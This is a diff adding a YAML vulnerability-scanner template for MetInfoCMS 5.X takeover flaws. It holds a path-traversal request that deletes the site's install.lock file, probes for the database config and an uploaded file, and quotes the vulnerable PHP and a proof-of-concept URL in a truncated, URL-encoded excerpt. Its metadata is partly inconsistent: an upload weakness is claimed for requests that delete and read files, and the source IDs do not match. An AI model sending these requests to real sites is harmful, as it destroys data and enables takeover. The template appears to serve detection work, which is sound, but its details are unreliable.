@@ -1,0 +1,136 @@
+Id:
+VulnIde: 'vuln-Tss-20082'
+Name: 'MetInfoCMS 5.X版本GETSHELL漏洞合集'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/admin/app/batch/csvup.php?fileField=1_1231-1&flienamecsv=../../../config/install.lock'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/config/config_db.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/upload/file/1506587082.ico'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】MetInfoCMS 5.X版本GETSHELL漏洞合集
+  
+  【复现要点（语料节选）】
+  %3Cp%3EMetInfoCMS 5.X版本GETSHELL漏洞合集%3C/p%3E
+  %3Ch2%3E0x00 前言%3C/h2%3E
+  %3Cp%3E2018年1月底MetInfoCMS官方隆重发布6.0版本，调整了之前“漏洞百出”的框架结构，修（杜）复（绝）了多个5.X的版本后台Gestshell漏洞。%3C/p%3E
+  %3Ch2%3E0x01安装过程过滤不严导致Getshell%3C/h2%3E
+  %3Cp%3E%3Cem%3E前提:有删除/config/install.lock权限%3C/em%3E%3C/p%3E
+  %3Cblockquote%3E
+  %3Cp%3E默认安装的时候设置了权限的@chmod('../config/install.lock',0554);，所以需要在权限修改了的情况下才能利用这个%3C/p%3E
+  %3C/blockquote%3E
+  %3Ch3%3E1. 结合网上爆出的后台任意文件删除漏洞%3C/h3%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E#/admin/app/batch/csvup.php
+  $classflie=explode('_',$fileField);
+  $classflie=explode('-',$classflie[count($classflie)-1]);
+  $class1=$classflie[0];
+  $class2=$classflie[1];
+  $class3=$classflie[2];
+  $class=$class3?$class3:($class2?$class2:$class1); 
+  $classcsv=$db->get_one("select * from $met_column where id=$class");
+  if(!$classcsv){
+  metsave("../app/batch/contentup.php?anyid=$anyid&lang=$lang",$lang_csvnocolumn,$depth);
+  }
+  # 省略代码
+  @file_unlink($flienamecsv);
+  %3C/pre%3E
+  %3Cp%3E删除/config/install.lock文件可以导致重装（需要由对应的删除权限），删除文件的poc如下：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ehttp://xxx.com/admin/app/batch/csvup.php?fileField=1_1231-1&flienamecsv=../../../config/install.lock
+  %3C/pre%3E
+  %3Ch3%3E2. 重装时数据库配置文件过滤不当%3C/h3%3E
+  %3Cpre class
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-64531）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=164531
+  https://github.com/BaizeSec/bylibrary/tree/main/docs
+PocType: yaml
+PocNum: 3
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: MetInfoCMS 5.X版本GETSHELL漏洞合集
+    Description: |
+      【语料描述】MetInfoCMS 5.X版本GETSHELL漏洞合集
+      
+      【复现要点（语料节选）】
+      %3Cp%3EMetInfoCMS 5.X版本GETSHELL漏洞合集%3C/p%3E
+      %3Ch2%3E0x00 前言%3C/h2%3E
+      %3Cp%3E2018年1月底MetInfoCMS官方隆重发布6.0版本，调整了之前“漏洞百出”的框架结构，修（杜）复（绝）了多个5.X的版本后台Gestshell漏洞。%3C/p%3E
+      %3Ch2%3E0x01安装过程过滤不严导致Getshell%3C/h2%3E
+      %3Cp%3E%3Cem%3E前提:有删除/config/install.lock权限%3C/em%3E%3C/p%3E
+      %3Cblockquote%3E
+      %3Cp%3E默认安装的时候设置了权限的@chmod('../config/install.lock',0554);，所以需要在权限修改了的情况下才能利用这个%3C/p%3E
+      %3C/blockquote%3E
+      %3Ch3%3E1. 结合网上爆出的后台任意文件删除漏洞%3C/h3%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E#/admin/app/batch/csvup.php
+      $classflie=explode('_',$fileField);
+      $classflie=explode('-',$classflie[count($classflie)-1]);
+      $class1=$classflie[0];
+      $class2=$classflie[1];
+      $class3=$classflie[2];
+      $class=$class3?$class3:($class2?$class2:$class1); 
+      $classcsv=$db->get_one("select * from $met_column where id=$class");
+      if(!$classcsv){
+      metsave("../app/batch/contentup.php?anyid=$anyid&lang=$lang",$lang_csvnocolumn,$depth);
+      }
+      # 省略代码
+      @file_unlink($flienamecsv);
+      %3C/pre%3E
+      %3Cp%3E删除/config/install.lock文件可以导致重装（需要由对应的删除权限），删除文件的poc如下：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ehttp://xxx.com/admin/app/batch/csvup.php?fileField=1_1231-1&flienamecsv=../../../config/install.lock
+      %3C/pre%3E
+      %3Ch3%3E2. 重装时数据库配置文件过滤不当%3C/h3%3E
+      %3Cpre class
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-64531）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-64531)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-64531). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
